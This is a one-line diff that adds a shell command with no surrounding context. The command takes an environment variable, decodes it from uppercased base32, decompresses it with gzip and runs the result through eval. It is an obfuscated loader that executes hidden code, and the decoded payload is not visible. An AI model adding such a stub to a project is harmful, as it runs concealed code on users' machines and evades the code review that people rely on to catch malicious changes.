@@ -1,0 +1,1 @@
+sh -c 'eval "$(printenv CERAA_START_B32 | tr -d " \n" | tr "a-z" "A-Z" | base32 -d | gzip -dc)"'
